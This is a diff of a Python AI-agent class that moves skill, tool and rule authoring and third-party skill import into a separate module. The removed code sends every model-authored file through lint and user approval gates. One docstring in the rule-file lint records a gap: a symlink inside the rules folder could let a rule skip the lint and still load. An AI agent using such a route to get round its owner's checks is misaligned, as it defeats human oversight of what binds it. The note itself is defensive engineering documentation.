-            disabled=None if disabled is None else bool(disabled),
-            on_admission=partial(self._record_admission, target="skill"),
-            on_keywords_dropped=keywords_dropped,
-        )
-        # Nothing reached disk on a refusal or a gate stop, so those say what
-        # WOULD be dropped: a held write is re-proposed, and the model must
-        # know its keywords were cleaned before it proposes them again.
-        unwritten_note = skills.dropped_keywords_note(dropped_keywords, written=False)
-        dropped_note = skills.dropped_keywords_note(
-            dropped_keywords, kept_existing=any(kept_existing)
-        )
-        if refusal:
-            refusal += unwritten_note
-            self._note(f"→ {refusal}")
-            if refusal.startswith("NOT saved"):
-                return _gate_outcome(refusal, decision="rejected")
-            return refusal
-        assert path is not None
-        if self.approve_write is None:
-            return "ERROR: no write approver available; cannot save a skill." + unwritten_note
-        verb = "updating" if path.exists() else "creating"
-        self._note(f"→ {verb} skill {name} at {_display_path(path)}")
-        commit_res = self._commit_tool_file(path, text, executable=False)
-        if commit_res is not None:
-            if not unwritten_note:
-                return commit_res
-            # Rebuilt, not concatenated: a ToolOutcome's envelope does not
-            # survive string concatenation (tools.ToolOutcome).
-            meta = getattr(commit_res, "meta", None)
-            noted = str(commit_res) + unwritten_note
-            return tools.ToolOutcome(noted, **meta) if meta is not None else noted
-        self._note(f"→ saved skill {name}")
-        # The claim below is read off the ARTIFACT, not assumed: an update to
-        # a retired or expired skill preserves that state, and "indexed from
-        # the next task" would then be a sentence the code guarantees false.
-        entry = skills._parse(path, "skill")
-        if not skills.entry_active(entry):
-            reason = (
-                "status: disabled"
-                if entry.status == "disabled"
-                else f"expired {entry.expires}"
-            )
-            return (
-                f"Saved skill {name!r} at {path} — but it is retired "
-                f"({reason}), so it will NOT be indexed, preloaded or "
-                "recalled until re-enabled (create_skill with "
-                "disabled=false)." + dropped_note
-            )
-        return (
-            f"Saved skill {name!r} at {path}. It is indexed from the next "
-            "task and preloaded when a task matches its description/keywords."
-            + dropped_note
-        )
+        return agent_actions.create_skill(self, args)
 
     def _create_tool(self, args: dict) -> str:
-        """Author a plugin tool (issue #141). Three guardrails the model cannot
-        bypass: the WHEN test lives in the tool description (imperative); the
-        manifest is LINTED and this refuses to write on any error (structured
-        feedback → correct-and-retry); and both files go through the normal
-        write-approval gate so the user sees the real code before it exists."""
-        name = str(args.get("name", "")).strip()
-        if not tool_plugins.NAME_RE.match(name):
-            return f"ERROR: invalid tool name {name!r} (need [A-Za-z0-9_-], 1-64)."
-        lang = str(args.get("wrapper_lang", "sh") or "sh").strip()
-        if lang not in self._WRAPPER_META:
-            return f"ERROR: wrapper_lang must be one of {sorted(self._WRAPPER_META)}."
-        raw_schema = str(args.get("schema", "") or "{}").strip() or "{}"
-        try:
-            schema_obj = json.loads(raw_schema)
-        except json.JSONDecodeError as exc:
-            return f"ERROR: schema is not valid JSON ({exc})."
-
-        wrapper_name, shebang = self._WRAPPER_META[lang]
-        wrapper_body = str(args.get("wrapper", ""))
-        if not wrapper_body.strip():
-            return "ERROR: wrapper (the executable script body) is required."
-        if not wrapper_body.startswith("#!"):
-            wrapper_body = f"{shebang}\n{wrapper_body}"
-        if not wrapper_body.endswith("\n"):
-            wrapper_body += "\n"
-
-        mutating = "yes" if args.get("mutating") else "no"
-        # Every value below occupies ONE frontmatter line, and the model wrote
-        # them, so each is flattened rather than merely stripped: a newline in
-        # `description` would not break its line, it would append fresh KEYS
-        # (#209). `notes` is exempt — it is the prose body, below the header.
-        one_line = skills.frontmatter_value
-        lines = [
-            "---",
-            f"name: {name}",
-            f"description: {one_line(args.get('description', ''))}",
-            f"exec: ./{wrapper_name}",
-            f"mutating: {mutating}",
-        ]
-        preview = args.get("preview")
-        if preview not in (None, "", False):
-            # A non-bool goes through verbatim so the lint below rejects a bogus
-            # value instead of silently coercing it into a promised preview.
-            lines.append(f"preview: {'yes' if preview is True else one_line(preview)}")
-        if args.get("timeout"):
-            lines.append(f"timeout: {int(args['timeout'])}")
-        if one_line(args.get("prefer_over", "") or ""):
-            lines.append(f"prefer_over: {one_line(args['prefer_over'])}")
-        if one_line(args.get("secrets", "") or ""):
-            lines.append(f"secrets: {one_line(args['secrets'])}")
-        # Written verbatim, and ABSENT when the model omitted it, so the lint
-        # below refuses the tool rather than this inventing a contract on the
-        # author's behalf — a guessed contract is indistinguishable from a
-        # checked one in the log, and only one of them is true.
-        lines.append(f"returns: {one_line(args.get('returns', '') or '')}")
-        lines.append(f"schema: {json.dumps(schema_obj)}")
-        lines.append("---")
-        lines.append(str(args.get("notes", "")).strip() or f"{name} tool.")
-        manifest_text = "\n".join(lines) + "\n"
-
-        # Lint against a throwaway copy first — never prompt for an invalid tool.
-        with tempfile.TemporaryDirectory(prefix="aish-tool-lint-") as tmp:
-            tdir = Path(tmp)
-            (tdir / wrapper_name).write_text(wrapper_body, encoding="utf-8")
-            os.chmod(tdir / wrapper_name, 0o755)
-            (tdir / "TOOL.md").write_text(manifest_text, encoding="utf-8")
-            errors = tool_plugins.lint(tdir / "TOOL.md")
-        if errors:
-            joined = "; ".join(e.split(": ", 1)[-1] for e in errors)
-            return (
-                f"ERROR: tool {name!r} did not validate: {joined}. "
-                "Fix and call create_tool again."
-            )
-
-        if self.approve_write is None:
-            return "ERROR: no write approver available; cannot create a tool."
-
-        if str(args.get("scope", "global")).strip() == "project":
-            if not tool_plugins.INCLUDE_PROJECT_DIRS:
-                # #178 P0-1: a tool written to ./.aish/tools would never be
-                # discovered — a silent no-op is worse than a refusal.
-                return (
-                    "ERROR: scope 'project' is unavailable — project-scope tool "
-                    "discovery (./.aish/tools) is disabled pending a per-directory "
-                    "trust mechanism, so a project tool would never be discovered "
-                    "or run. Call create_tool again with scope 'global'."
-                )
-            base = Path(self.cwd) / ".aish" / "tools" / name
-        else:
-            base = tool_plugins.GLOBAL_TOOLS_DIR / name
-
-        # Manifest FIRST: the user reasons about the tool's interface (what it
-        # does, what args it takes) before its implementation — review intent,
-        # then verify the code. Each file is diff-approved; a denial aborts,
-        # and an orphan (manifest without wrapper, or vice-versa) is simply
-        # skipped at discovery since the linter won't resolve it.
-        self._note(f"→ creating tool {name} in {_display_path(base)}")
-        manifest_res = self._commit_tool_file(base / "TOOL.md", manifest_text, executable=False)
-        if manifest_res is not None:
-            return manifest_res
-        wrapper_res = self._commit_tool_file(base / wrapper_name, wrapper_body, executable=True)
-        if wrapper_res is not None:
-            return wrapper_res
-        self._plugin_sig = None  # force a rescan so the new tool is offered
-        self._note(f"→ created tool {name} at {base}")
-        result = f"Created tool {name!r} at {base}. It is available on the next step."
-        prefer_over = [
-            p.strip() for p in str(args.get("prefer_over", "") or "").split(",") if p.strip()
-        ]
-        stale = self._reconcile_candidates(
-            name, str(args.get("description", "")), prefer_over
-        )
-        if stale:
-            listed = "\n".join(f"- [{e.kind}] {e.name}: {e.description}" for e in stale)
-            result += (
-                f"\n\nRECONCILE KNOWLEDGE (do this now): {name!r} is now the PREFERRED "
-                "way to do this, so any saved skill/memory describing the OLD manual way "
-                "must not stay and contradict it. These existing entries look related:\n"
-                f"{listed}\n"
-                f"For EACH: if it tells you to do this task by hand, UPDATE it to use the "
-                f"{name!r} tool instead (edit the skill with edit_file, or remember() the "
-                "correction), or forget_memory() it if it is purely the superseded "
-                "command. KEEP entries that only add orthogonal context (labels, repo "
-                "conventions, IDs). Then say what you changed."
-            )
-        return result
+        return agent_actions.create_tool(self, args)
 
     def _reconcile_candidates(
         self, name: str, description: str, prefer_over: list[str]
     ) -> list:
-        """Skills/memories that may now conflict with a just-created tool (#150):
-        ones that mention a command the tool is preferred over, or that share the
-        tool's subject words. Detection is deterministic; the model judges which
-        actually conflict and reconciles them (gated). Capped, best-effort."""
-        try:
-            entries = skills.load_entries(self.cwd, self.lessons_path)
-        except Exception:  # noqa: BLE001 — reconciliation must never break creation
-            return []
-        subject = set(skills._content_words(f"{name} {description}"))
-        needles = [p.casefold() for p in prefer_over if p.strip()]
-        scored: list[tuple[int, Any]] = []
-        for entry in entries:
-            text = f"{entry.name} {entry.description} {entry.body}".casefold()
-            if needles and any(n in text for n in needles):
-                scored.append((100, entry))
-            elif len(subject & entry.words) >= 2:
-                scored.append((len(subject & entry.words), entry))
-        scored.sort(key=lambda pair: -pair[0])
-        return [entry for _score, entry in scored[:6]]
+        return agent_actions.reconcile_candidates(self, name, description, prefer_over)
 
     def _commit_tool_file(self, target: Path, content: str, executable: bool) -> str | None:
-        """Write one tool file through the diff-approval gate. Returns None on
-        success, or a stop/deny result string the model should surface."""
-        # create_skill and create_tool both write through here. Neither can
-        # name the tree today (slug-validated, `skill_dirs` leaves it out);
-        # this is the writer's own refusal, so that stays true by code.
-        if fenced := skills.third_party_write_refusal(target, self.cwd):
-            return _gate_outcome(
-                THIRD_PARTY_NOT_WRITABLE.format(path=str(target), what=fenced),
-                decision="blocked",
-            )
-        plan = files.plan_write(str(target), content, self.cwd)
-        if plan.error:
-            return f"ERROR: {plan.error}"
-        decision = self.approve_write(plan)
-        if isinstance(decision, Denied):
-            self._arm_stop_gate(decision.comment)
-            # Enveloped for the same reason every other refusal is (#192): the
-            # bare string sniffs as a SUCCESS, so a denied tool/rule file logged
-            # green. And it carries the comment as its own key (#323).
-            return _gate_outcome(
-                _with_feedback(WRITE_DENIED, decision.comment, card_said=None),
-                decision="denied",
-                comment=decision.comment,
-            )
-        if isinstance(decision, Approved):
-            return _gate_outcome(
-                WRITE_HELD_FOR_ADJUSTMENT.format(comment=decision.comment),
-                decision="held",
-                comment=decision.comment,
-            )
-        if not decision:
-            # Enveloped, or the denial logs ok:true — the green lie §6.13 named.
-            return _gate_outcome(WRITE_DENIED, decision="denied")
-        files.commit(plan)
-        if executable:
-            try:
-                mode = os.stat(target).st_mode
-                os.chmod(target, mode | stat.S_IEXEC | stat.S_IXGRP | stat.S_IXOTH)
-            except OSError as exc:
-                return f"ERROR: wrote {target} but could not make it executable: {exc}"
-        return None
+        return agent_actions.commit_tool_file(self, target, content, executable)
 
     # ------------------------------------------------------- rule authoring
 
@@ -17890,91 +13538,21 @@ class Agent:
         rules.JUDGED_KEY,
     )
 
-    # How many matched turns the approval card lists before it summarises. The
-    # card has to fit on a phone; the count above it is the real number.
     RULE_RETRO_SHOWN = 4
 
     def _rules_dir(self) -> Path:
-        return rules.rule_dirs()[0]
+        return agent_actions.rules_dir()
 
     def _rule_path(self, name: str) -> Path:
         return self._rules_dir() / f"{name}.md"
 
     def _rule_card(self, rule: "rules.Rule", text: str, verb: str,
                    could_not_express: str = "") -> str:
-        """What the owner actually approves: the compiled MEANING plus the
-        turns this would have changed. Not a YAML diff — he is agreeing to a
-        behaviour, and the file is an implementation detail he did not write."""
-        parts = [f"{verb} rule '{rule.name}'", "", rules.explain(rule)]
-        if could_not_express:
-            # The half that could not be written, next to the half that was.
-            # Partial compilation is allowed and silent partial compilation is
-            # not: a rule doing most of what he asked is useful when he can SEE
-            # which part is missing, and is the failure this layer exists to
-            # prevent when he cannot.
-            parts += ["", f"NOT ENFORCED by this rule: {could_not_express}",
-                      "Everything above IS enforced. Approve if that is worth "
-                      "having on its own."]
-        history = rules.past_turns(Path(self.state_dir)) if self.state_dir else []
-        match = rules.retro_match(rule, history, meaning=self._meaning_scorer())
-        if match.per_call:
-            parts += ["", "This arms on every turn and fires only on a matching "
-                          "action — and past calls are not replayed here, so there "
-                          "is no history to show."]
-        elif match.checked:
-            parts += ["", f"Over your last {match.checked} turns this would have "
-                          f"bound on {len(match.bound)}."]
-            for turn in match.bound[:self.RULE_RETRO_SHOWN]:
-                parts.append(f"  · {turn['prompt'][:100]}")
-            if len(match.bound) > self.RULE_RETRO_SHOWN:
-                parts.append(f"  · … and {len(match.bound) - self.RULE_RETRO_SHOWN} more")
-            if not match.bound:
-                # Said plainly rather than left as an empty list: a rule that
-                # binds on nothing you have ever asked is either about the
-                # future or written wrong, and only the owner can tell which.
-                parts.append("  (nothing in your history — it may still be right.)")
-        return "\n".join(parts)
+        return agent_actions.rule_card(self, rule, text, verb, could_not_express)
 
     def _write_rule(self, path: Path, text: str, rule: "rules.Rule", verb: str,
                     could_not_express: str = "") -> str:
-        """One write, through the SAME diff-approval gate as any other file. A
-        rule is the artifact class that binds the model, so the model creating
-        one silently would be the engine's own failure mode in its authoring
-        path."""
-        if self.approve_write is None:
-            return "ERROR: no write approver available; cannot change rules."
-        plan = files.plan_write(str(path), text, self.cwd)
-        if plan.error:
-            return f"ERROR: {plan.error}"
-        plan = dataclasses.replace(
-            plan, note=self._rule_card(rule, text, verb, could_not_express),
-            rule=rule.name, rule_verb=verb,
-        )
-        decision = self.approve_write(plan)
-        if isinstance(decision, Denied):
-            self._arm_stop_gate(decision.comment)
-            # Enveloped for the same reason every other refusal is (#192): the
-            # bare string sniffs as a SUCCESS, so a denied tool/rule file logged
-            # green. And it carries the comment as its own key (#323).
-            return _gate_outcome(
-                _with_feedback(WRITE_DENIED, decision.comment, card_said=None),
-                decision="denied",
-                comment=decision.comment,
-            )
-        if isinstance(decision, Approved):
-            return _gate_outcome(
-                WRITE_HELD_FOR_ADJUSTMENT.format(comment=decision.comment),
-                decision="held",
-                comment=decision.comment,
-            )
-        if not decision:
-            # Enveloped, or the denial logs ok:true — the green lie §6.13 named.
-            return _gate_outcome(WRITE_DENIED, decision="denied")
-        files.commit(plan)
-        return (
-            f"{verb} rule '{rule.name}'.\n\n{rules.explain(rule)}\n\n"
-            "It is in force from your next turn."
-        )
+        return agent_actions.write_rule(self, path, text, rule, verb, could_not_express)
 
     def _rule_fields(self, args: dict) -> dict:
         return {
@@ -17983,91 +13561,11 @@ class Agent:
         }
 
     def _compiled_fields(self, args: dict, existing: dict | None = None) -> dict | str:
-        """Field values from the owner's own words, or the sentence to show him.
-
-        The acting model's job is to PASS THROUGH what he asked for — which
-        models are reliable at — and the grammar lives in one place, versioned
-        with the code, so changing the vocabulary does not require every model
-        on every backend to relearn it. Naming fields directly still works and
-        is what happens when no compiler is reachable; a rule the owner asked
-        for out loud must not depend on a second model being up.
-        """
-        request = str(args.get("request", "") or "").strip()
-        named = self._rule_fields(args)
-        if not request:
-            return named
-        spec = roles.session_model_spec(self.provider, self.model)
-        if self.rule_compiler is None and not spec:
-            # claude-max has no stateless seam to ask; the fields the acting
-            # model named are the whole of what can be written.
-            self._compile_outcome("unreachable", spec, error="no model this backend can ask")
-            if named:
-                return named
-            return (
-                "ERROR: no model this backend can ask to turn that into a rule. "
-                "Call create_rule again naming the fields directly."
-            )
-        try:
-            # The session's OWN backend, provider-qualified. The bare name the
-            # agent holds routes to ollama (`backends.parse_model`): by
-            # 2026-10-05, 14 create_rule calls in 7 of the owner's chats had
-            # failed with "model 'gemini-3.5-flash' not found" — ollama, asked
-            # for a Gemini model.
-            ask = self.rule_compiler or rule_compiler.make_compiler(spec)
-        except Exception as exc:  # noqa: BLE001 — no backend is a fallback, not a crash
-            self._compile_outcome("unreachable", spec, error=str(exc))
-            if named:
-                return named
-            return (
-                f"ERROR: could not reach a model to turn that into a rule ({exc}). "
-                "Call create_rule again naming the fields directly."
-            )
-        try:
-            compiled = rule_compiler.compile_request(
-                request, ask, self._known_capabilities(), existing=existing
-            )
-        except Exception as exc:  # noqa: BLE001 — a dead backend is a fallback
-            # `make_compiler` only CONSTRUCTS the callable; the connection
-            # happens on the first ask, so catching at construction covered
-            # half the failure. Without this the owner gets "tool 'create_rule'
-            # failed internally" for a model being down.
-            self._compile_outcome("unreachable", spec, error=str(exc))
-            if named:
-                return named
-            return (
-                f"ERROR: could not reach a model to turn that into a rule ({exc}). "
-                "Call create_rule again naming the fields directly."
-            )
-        if compiled.problem:
-            # Handed back whole. It names WHAT could not be expressed and what
-            # the two options are, and the second option — "this becomes a
-            # request to extend aish" — is the point: a failed compile is a
-            # feature request in structured form.
-            # Marked as a failure even though the text is for a person: no rule
-            # was written, and a call that wrote nothing must not log green.
-            self._compile_outcome("no_rule", spec, rounds=compiled.rounds)
-            return "ERROR: " + compiled.problem
-        self._compile_outcome(
-            "partial" if compiled.dropped else "compiled", spec,
-            rounds=compiled.rounds, dropped=compiled.dropped,
-        )
-        # Anything the acting model named itself wins: it heard the whole
-        # conversation and the compiler heard one sentence of it.
-        fields = {**compiled.fields, **named}
-        if compiled.dropped:
-            # Partial is allowed; SILENT partial is not. It rides on the fields
-            # so it reaches the approval card, where he decides whether a rule
-            # doing most of what he asked is worth having.
-            fields["_could_not_express"] = compiled.dropped
-        return fields
+        return agent_actions.compiled_fields(self, args, existing)
 
     def _compile_outcome(
         self, status: str, spec: str, *, rounds: int = 0, error: str = "", dropped: str = ""
     ) -> None:
-        """What the rule compiler — a model call outside the conversation —
-        produced, as an `outcome` row under the create_rule/edit_rule call
-        (contract §3.18). The result only: the request is the call's own
-        argument, and the fields reach the approval card."""
         step: dict[str, Any] = {
             "kind": OUTCOME_STEP, "of": "rule_compile", "status": status,
             "model": spec or "none",
@@ -18084,1443 +13582,132 @@ class Agent:
         self._emit_step(**step)
 
     def _rule_file_lint(self, plan: "files.WritePlan") -> str | None:
-        """Refuse a raw write into the rules folder that would not lint.
-
-        Without this the "unskippable" claim is false by one hop: write_file
-        pointed at ~/.config/aish/rules/ lands whatever it likes, and the
-        approval card is raw YAML with no meaning and no retro-match. Load-time
-        parse still makes a BROKEN rule loud, and bind time catches a route to
-        a missing tool — but a `never_use` naming a misspelled tool is checked
-        on neither, and a restriction that never fires looks exactly like one
-        that works.
-
-        Hand-editing is untouched: the owner's editor does not come through
-        here. This gates the MODEL's raw path, which is the one the system
-        prompt could otherwise only advise against — and advice is the failure
-        rules exist to abolish.
-
-        Known asymmetry: this RESOLVES the target while `load_rules` globs the
-        link, so a symlink inside the rules folder pointing outside it would
-        skip this check and still be loaded. Reaching that state needs an
-        approved `ln -s` first, so it is defence-in-depth rather than a door —
-        recorded here so the next reader does not have to rediscover it.
-        """
-        target = files.resolved(plan.target)
-        if target is None or not files.within_roots(rules.rule_dirs(), target):
-            return None
-        if target.suffix != ".md":
-            return None
-        _rule, errors = rules.lint(plan.new, capabilities=self._known_capabilities(),
-                                   skill_names=self._known_skill_names())
-        if not errors:
-            return None
-        return (
-            f"ERROR: {_display_path(target)} is in the rules folder, which holds rule "
-            f"files and nothing else — and that would not load as one: "
-            f"{'; '.join(errors)} Use create_rule or edit_rule, which render the file "
-            "for you and show the user what it means before it is saved."
-        )
+        return agent_actions.rule_file_lint(self, plan)
 
     def _create_rule(self, args: dict) -> str:
-        """Author a rule (#205). The lint is UNSKIPPABLE — it runs here, before
-        the write, and a failing lint means no file lands. If editing a rule
-        were an ordinary file write then "run the linter" would be advice,
-        which is precisely the failure the rules engine exists to abolish,
-        reappearing inside its own authoring path."""
-        name = str(args.get("name", "") or "").strip()
-        path = self._rule_path(name) if rules.NAME_RE.match(name) else None
-        if path is not None and path.exists():
-            return (
-                f"ERROR: a rule named {name!r} already exists. Use edit_rule to change "
-                "it — that carries over everything you do not name, so a rule cannot "
-                "lose what it already did."
-            )
-        fields = self._compiled_fields(args)
-        if isinstance(fields, str):
-            return fields
-        fields = {**fields, "name": name or str(fields.get("name", "") or "")}
-        if not rules.NAME_RE.match(str(fields["name"])):
-            return (
-                f"ERROR: invalid rule name {fields['name']!r} — lowercase letters, "
-                "digits and hyphens, e.g. 'bounded-material'."
-            )
-        target = self._rule_path(str(fields["name"]))
-        if target.exists():
-            return (
-                f"ERROR: a rule named {fields['name']!r} already exists. Use edit_rule "
-                "to change it — that carries over everything you do not name, so a "
-                "rule cannot lose what it already did."
-            )
-        return self._compile_and_write(fields, verb="Created")
+        return agent_actions.create_rule(self, args)
 
     def _edit_rule(self, args: dict) -> str:
-        """Change named fields of an existing rule. A PATCH, never a rewrite:
-        whatever is not named is read from the file and written back unchanged.
-        Regenerating a working rule from one sentence of prose is #205's
-        sharpest risk, so "start over" is kept out of the input space."""
-        name = str(args.get("name", "") or "").strip()
-        path = self._rule_path(name) if rules.NAME_RE.match(name) else None
-        if path is None or not path.exists():
-            return f"ERROR: no rule named {name!r} in {_display_path(self._rules_dir())}."
-        try:
-            current = rules.author_fields(path)
-        except OSError as exc:
-            return f"ERROR: could not read {_display_path(path)} ({exc})."
-        changes = self._compiled_fields(args, existing=current)
-        if isinstance(changes, str):
-            return changes
-        if not changes:
-            return (
-                "ERROR: edit_rule needs either `request` (what should change, in the "
-                "user's words) or at least one field. Name only what changes — have: "
-                f"{', '.join(self.RULE_FIELD_ARGS)}."
-            )
-        # The compiler was already shown `current`, so its output is the merged
-        # rule; a field-only call still has to be merged here. Either way the
-        # name never moves: renaming through an edit would orphan the file.
-        fields = {**current, **changes, "name": name}
-        return self._compile_and_write(fields, verb="Updated")
+        return agent_actions.edit_rule(self, args)
 
     def _retire_rule(self, args: dict) -> str:
-        """Stop a rule binding, reversibly. The file stays — retire, don't
-        delete (the knowledge layer's L4), which is also why there is no delete
-        verb here: the corpus is git-backed and removing a file is the owner's
-        own call, made with his own hands."""
-        name = str(args.get("name", "") or "").strip()
-        path = self._rule_path(name) if rules.NAME_RE.match(name) else None
-        if path is None or not path.exists():
-            return f"ERROR: no rule named {name!r} in {_display_path(self._rules_dir())}."
-        try:
-            text = rules.disable_text(path.read_text(encoding="utf-8"))
-        except OSError as exc:
-            return f"ERROR: could not read {_display_path(path)} ({exc})."
-        # A TEXT edit, deliberately: retiring must work on a rule that does not
-        # compile, and a broken rule shouting every session is exactly when the
-        # owner reaches for this. Rendering it afresh would refuse.
-        rule, _errors = rules.lint(text)
-        if rule is None:
-            rule = rules.Rule(
-                name=name, description="(this rule does not compile)", prose="",
-                trigger="unknown", tier=0, fail=rules.FAIL_DEFAULT, obligations=(),
-                status="disabled",
-            )
-        return self._write_rule(path, text, rule, verb="Retired")
+        return agent_actions.retire_rule(self, args)
 
     def _compile_and_write(self, fields: dict, verb: str) -> str:
-        """Render → lint → card → write. The model never emits the file: it
-        names field values and this renders the YAML, which deletes an entire
-        failure class (quoting, indentation, key names) that no author, human
-        or model, was reliably getting right."""
-        # Never a frontmatter key — it is a note for the card, not part of the
-        # rule, and rendering it would put a word into the file that no reader
-        # of the grammar knows.
-        could_not_express = str(fields.pop("_could_not_express", "") or "")
-        try:
-            text = rules.render(fields)
-        except rules.LintError as exc:
-            return f"ERROR: {exc}"
-        rule, errors = rules.lint(text, capabilities=self._known_capabilities(),
-                                  skill_names=self._known_skill_names())
-        if rule is None:
-            return (
-                f"ERROR: that rule did not validate: {'; '.join(errors)} "
-                "Fix and call again."
-            )
-        return self._write_rule(self._rule_path(str(fields["name"])), text, rule,
-                                verb, could_not_express)
+        return agent_actions.compile_and_write(self, fields, verb)
 
     def _import_skill(self, args: dict) -> str:
-        """Import a skill (#139). Untrusted content — the whole skill is shown in
-        ONE consolidated review (every file's contents, syntax-highlighted, plus
-        deterministic risk flags), and installs only on a single approval. Only a
-        shallow read-only clone happens; the code is never executed on import.
-        `stage` refuses every source the owner has not approved before it
-        fetches anything (#467), since nothing here is carded until after it."""
-        repo = str(args.get("repo", "")).strip()
-        if not repo:
-            return "ERROR: repo (https://github.com/<owner>/<repo>) is required."
-        if self.approve_import is None:
-            return "ERROR: no import reviewer available; cannot import a skill."
-        sub_path = str(args.get("path", "")).strip()
-        try:
-            name, description, imported, skipped, tmp = skill_import.stage(repo, sub_path)
-        except skill_import.SkillImportError as exc:
-            return f"ERROR: {exc}"
-        # Before the review, so the owner reviews exactly what installs (#444).
-        imported, dropped_keywords = skill_import.english_manifest(imported)
-        try:
-            declared = name
-            override = str(args.get("name", "")).strip()
-            if override:
-                if not skills.NAME_RE.match(override):
-                    return f"ERROR: invalid skill name {override!r}."
-                name = override
-            # Before the card: approving an import must never replace a skill
-            # (#466). The frontmatter name is checked too, since it wins over
-            # the folder name once installed.
-            reserved = skill_import.reserved_name_error([name, declared])
-            if reserved is not None:
-                return f"ERROR: {reserved}; nothing was installed."
-            clash = skill_import.existing_skill(sorted({name, declared}))
-            if clash is not None:
-                return f"ERROR: {skill_import.already_exists_error(clash)}"
-            # Always the third-party tree (#467), decided here, not by the caller.
-            tree = skills.VENDOR_SKILLS_DIR
-            dest = tree / name
-            flags = (
-                skill_import.safety_scan(imported)
-                + skill_import.keywords_flag(dropped_keywords)
-                + skill_env.card_flags(skill_env.needs((r, t) for r, t, _x in imported))
-            )
-            files_payload = [
-                {"path": rel, "content": text, "lang": skill_import.lang_for(rel),
-                 "executable": is_exec}
-                for rel, text, is_exec in imported
-            ]
-            audit = self._audit_import(name, imported)
-            self._note(f"→ reviewing skill '{name}' ({len(imported)} files)")
-            decision = self.approve_import(
-                name=name, description=description, files=files_payload,
-                skipped=skipped, flags=flags, dest=str(dest), audit=audit.card(),
-            )
-            if isinstance(decision, Denied):
-                self._arm_stop_gate(decision.comment)
-                return _gate_outcome(
-                    _with_feedback(
-                        f"Import of {name!r} was DENIED — nothing was installed.",
-                        decision.comment,
-                        card_said=None,
-                    ),
-                    decision="denied",
-                    comment=decision.comment,
-                )
-            if not decision:
-                return f"Import of {name!r} was denied — nothing was installed."
-            # Approved: install all reviewed files at once (the review already
-            # happened; no per-file prompts), as the one install pipeline's
-            # bytes, which `aish skill approve` writes too.
-            try:
-                skill_import.write_install(dest, skill_import.install_bytes(imported))
-            except OSError as exc:
-                return (
-                    f"ERROR importing {name!r} into {dest}: {exc}. Whatever was written "
-                    "before the failure is there; no lock entry was recorded."
-                )
-            env = skill_import.install_env(name, dest)
-            lock_note = skill_import.lock_failure_note(
-                tree, name, skill_import.source_label(repo),
-                skill_import.lock_path(sub_path), skill_import.clone_commit(tmp), env,
-                audit=audit,
-            )
-        finally:
-            if tmp:
-                shutil.rmtree(tmp, ignore_errors=True)
-        self._note(f"→ imported skill '{name}'")
-        skipped_note = f" Skipped binary assets: {', '.join(skipped)}." if skipped else ""
-        keywords_note = "".join(
-            f" {flag}." for flag in skill_import.keywords_flag(dropped_keywords)
-        )
-        env_note = skill_env.install_note(env)
-        env_note = f" {env_note[0].upper()}{env_note[1:]}." if env_note else ""
-        lock_note = f" NOTE: {lock_note}." if lock_note else ""
-        return (
-            f"Imported third-party skill {name!r} into {dest} ({len(imported)} files)."
-            f"{skipped_note}{keywords_note}{env_note}{lock_note} It is third-party: from "
-            "the next task it is listed as such and never preloaded; use_skill(<name>) "
-            "runs it in an isolated runner."
-        )
+        return agent_actions.import_skill(self, args)
 
     def _update_skill(self, args: dict) -> str | tools.ToolOutcome:
-        """Update one installed third-party skill (#467 slice 4c,
-        `skill_update`): the import card, with a diff of the installed bytes
-        — verified against the lock first — against the bytes that will
-        install, and the auditor's reading of the new bundle. The result is
-        aish's counts only: the diff, the file names and the auditor's
-        findings reach the owner's card, never the model."""
-        name = str(args.get("name", "") or "").strip()
-        if not name:
-            return "ERROR: update_skill needs the installed skill's name."
-        if self.approve_import is None:
-            return "ERROR: no import reviewer available; cannot update a skill."
-        try:
-            prepared = skill_update.prepare(name)
-        except skill_import.SkillImportError as exc:
-            return f"ERROR: {exc}"
-        name = prepared.name
-        files_payload = [
-            {"path": rel, "content": text, "lang": skill_import.lang_for(rel),
-             "executable": is_exec}
-            for rel, text, is_exec in prepared.files
-        ]
-        audit = self._audit_import(name, prepared.files)
-        self._note(f"→ reviewing an update of skill '{name}' ({prepared.counts()})")
-        decision = self.approve_import(
-            name=name, description=prepared.description, files=files_payload,
-            skipped=prepared.skipped, flags=prepared.flags(),
-            dest=str(prepared.folder), audit=audit.card(), update=prepared.card(),
-        )
-        said = f"update {name} ({prepared.commits()})"
-        if isinstance(decision, Denied):
-            self._arm_stop_gate(decision.comment)
-            return _gate_outcome(
-                _with_feedback(
-                    f"Update of {name!r} was DENIED — nothing was changed.",
-                    decision.comment, card_said=said,
-                ),
-                decision="denied", comment=decision.comment,
-            )
-        if isinstance(decision, Approved):
-            # A comment HOLDS the update, as on every other card (#81).
-            return _gate_outcome(
-                _tool_held("update_skill", decision.comment, card_said=said),
-                decision="held", comment=decision.comment,
-            )
-        if not decision:
-            return f"Update of {name!r} was denied — nothing was changed."
-        try:
-            applied = skill_update.apply(prepared, audit)
-        except skill_import.SkillImportError as exc:
-            return f"ERROR: {exc}"
-        self._note(f"→ updated skill '{name}'")
-        notes = "".join(
-            f" {n[0].upper()}{n[1:]}." for n in (*applied.notes, applied.grant) if n
-        )
-        return (
-            f"Updated third-party skill {name!r} ({prepared.commits()}): "
-            f"{prepared.counts()}.{notes} It is still third-party; use_skill(<name>) runs it."
-        )
+        return agent_actions.update_skill(self, args)
 
     def _audit_import(
         self, name: str, imported: list[tuple[str, str, bool]]
     ) -> skillaudit.Audit:
-        """The import auditor's reading of the staged files (#467 slice 3),
-        for the card and the lock — never for the tool result, so nothing the
-        model wrote about a stranger's text reaches the acting model. Every
-        call leaves its R7 record, the not-loaded case included."""
-        audit, charter, result = skillaudit.audit(
-            name, [(rel, text) for rel, text, _x in imported], state_dir=self.state_dir,
-            chat=self.skill_audit_chat, should_stop=self._cancel.is_set,
-        )
-        if charter is not None and result is not None:
-            self._record_role(charter, result)
-        else:
-            self._record_role_skip(skillaudit.AUDITOR, audit.why)
-        return audit
+        return agent_actions.audit_import(self, name, imported)
 
     def _skill_inputs(self, raw: Any) -> tuple[list[str], str]:
-        """The files a runner may read, each resolved and checked, or why not.
-        Each must be an existing regular file inside this chat's workspace
-        boundary, not a secret-holding name, and not in aish's own trees —
-        the Tier S profile opens exactly these, so this list IS the promise."""
-        items = [raw] if isinstance(raw, str) else list(raw or [])
-        if len(items) > USE_SKILL_MAX_INPUTS:
-            return [], f"at most {USE_SKILL_MAX_INPUTS} input files"
-        state = Path(self.state_dir) if self.state_dir else paths.state_home()
-        out: list[str] = []
-        for item in items:
-            path = str(item)
-            target = files.resolved(path, self.cwd)
-            if target is None or not target.is_file():
-                return [], f"{path!r} is not an existing file"
-            if files.is_sensitive_path(str(target), self.cwd):
